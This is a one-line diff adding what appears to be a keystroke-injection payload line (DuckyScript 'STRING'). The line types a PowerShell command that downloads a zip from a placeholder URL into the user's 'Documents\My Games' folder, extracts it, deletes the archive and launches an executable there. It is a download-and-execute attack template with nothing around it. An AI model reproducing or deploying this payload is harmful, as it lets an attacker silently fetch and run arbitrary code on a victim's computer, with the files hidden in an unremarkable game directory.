@@ -1,0 +1,1 @@
+STRING Invoke-WebRequest -Uri <ZIP URL> -OutFile "~\Documents\My Games\file.zip"; Expand-Archive -Path "~\Documents\My Games\file.zip" -DestinationPath "~\Documents\My Games\file"; Remove-Item "~\Documents\My Games\file.zip"; & '<EXE PATH>'
